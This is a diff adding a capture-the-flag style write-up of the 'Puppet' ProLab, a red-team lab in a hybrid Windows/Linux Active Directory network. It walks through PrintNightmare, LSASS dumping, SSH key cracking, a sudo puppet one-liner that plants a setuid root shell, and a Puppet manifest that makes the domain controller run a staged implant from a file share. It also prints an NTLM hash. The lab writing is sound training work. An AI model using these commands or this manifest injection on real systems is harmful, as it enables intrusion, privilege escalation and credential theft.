@@ -1,0 +1,105 @@
+---
+title: "Puppet ProLab Writeup"
+summary: "Hybrid Windows/Linux AD lab: Sliver C2 ops, PrintNightmare to SYSTEM, pivoting via Puppet master to domain admin."
+publishedAt: "2025-12-27"
+tag: "ProLab"
+---
+
+# Scenario
+
+You are tasked with performing a red team engagement on Puppet Inc. A Sliver C2 beacon is already running on an internal system. Puppet is a small Active Directory scenario where you operate through a C2 in a hybrid environment (Windows + Linux) managed by Puppet configuration management.
+
+![Lab topology](/images/projects/puppet-prolab/Pasted%20image%2020251227135022.png)
+
+# Overall View
+
+Hybrid Windows/Linux environment, managed by Puppet. The key tiers:
+
+- **Identity (Tier 0):** `DC01.puppet.vl` (Domain Controller)
+- **Windows infra (Tier 1):** `FILE01.puppet.vl` (repo/distribution point)
+- **Puppet master (Tier 1 Linux):** `PUPPET.puppet.vl` pushes manifests to all agents
+
+# Nmap Scan (C2 host)
+
+```bash
+# Nmap 7.93 scan initiated Sat Dec 27 12:59:11 2025
+21/tcp ftp (anon allowed)
+22/tcp ssh (OpenSSH 8.9p1)
+8443/tcp https-alt (Puppet/Sliver mtls)
+31337/tcp ssl/Elite (Sliver C2)
+```
+
+# Enumerating C2 server
+
+Pulled Sliver config via anonymous FTP, forwarded mtls port and connected. Multiple beacons from `FILE01` (`PUPPET\bruce.smith`).
+
+# Privilege Escalation on FILE01
+
+`Print Spooler` running → vulnerable to PrintNightmare.
+
+![PrintNightmare flow](/images/projects/puppet-prolab/Pasted%20image%2020251228131207.png)
+
+Used CVE-2021-1675 PowerShell exploit to add local admin `adm1n`, then spawned new Sliver implant with `runas`.
+
+UAC bypassed using `SspiUacBypass.exe`, gaining `NT AUTHORITY\SYSTEM` session.
+
+# Credential Harvesting
+
+Dumped SAM/SYSTEM for local hashes (defense-in-depth). Then procdumped `lsass.exe` and parsed with `pypykatz`, recovering `svc_puppet_win_t1` NTLM hash.
+
+# Pivot to `svc_puppet_win_t1`
+
+Migrated into a `ruby.exe` process owned by `svc_puppet_win_t1`. Enumerated shares on `dc01` and found an `it` share containing SSH keys and configs. Keys belonged to `svc_puppet_lin_t1` (Linux service account).
+
+# Pivot to `svc_puppet_lin_t1` (Puppet master)
+
+Cracked SSH key passphrase with `john` (`puppet`), removed passphrase, forwarded SSH over Sliver and logged into `puppet.vl` (Puppet master). User has passwordless sudo on `/usr/bin/puppet`.
+
+Puppet architecture recap: agents send Facts → master compiles catalog → agents apply manifests.
+
+![Puppet comms 1](/images/projects/puppet-prolab/Communication-Step1-1.webp)
+![Puppet comms 2](/images/projects/puppet-prolab/Communication-Step-2%201.webp)
+![Puppet comms 3](/images/projects/puppet-prolab/Communication-Step3-1.webp)
+
+Enumerated agent certs:
+
+```bash
+puppet cert -all
+# dc01.puppet.vl, file01.puppet.vl, pm01, puppet.puppet.vl
+```
+
+## Root on Puppet master
+
+Used GTFOBins for Puppet:
+
+```bash
+sudo puppet apply -e 'exec { "backdoor": command => "/bin/cp /bin/bash /tmp/rootbash; /bin/chmod +s /tmp/rootbash", path => "/bin:/usr/bin" }'
+/tmp/rootbash -p
+```
+
+Grabbed `/etc/krb5.keytab`, extracted NTLM/AES keys for `PUPPET$` with `keytabextract`:
+
+```
+NTLM: fbc20cac89df657f16ca2a36338df33d
+```
+
+# Push manifests to DC01
+
+Located manifests at `/etc/puppet/code/environments/production/manifests`. Added `site.pp` to execute staged implant from `FILE01` share on `dc01`:
+
+```puppet
+node 'dc01.puppet.vl' {
+  exec { 'pwn_dc':
+    command   => 'C:\\Windows\\System32\\cmd.exe /c \\\\file01.puppet.vl\\files\\update.exe',
+    logoutput => true,
+  }
+}
+```
+
+After the agent poll, a beacon appeared from `DC01` as `svc_puppet_win_t0` (domain admin).
+
+# Domain Admin → Root@puppet.vl flag
+
+Could not pull LSASS (not logged in). Used `SharpDPAPI machinetriage` to recover Task Scheduler DPAPI creds, yielding `PUPPET\root` credential string. Final flag was `root@puppet.vl` password.
+
+This lab showcased chained pivoting: C2 → PrintNightmare → service accounts → Puppet master abuse → manifest injection → domain admin → DPAPI secret recovery. Happy pwning!
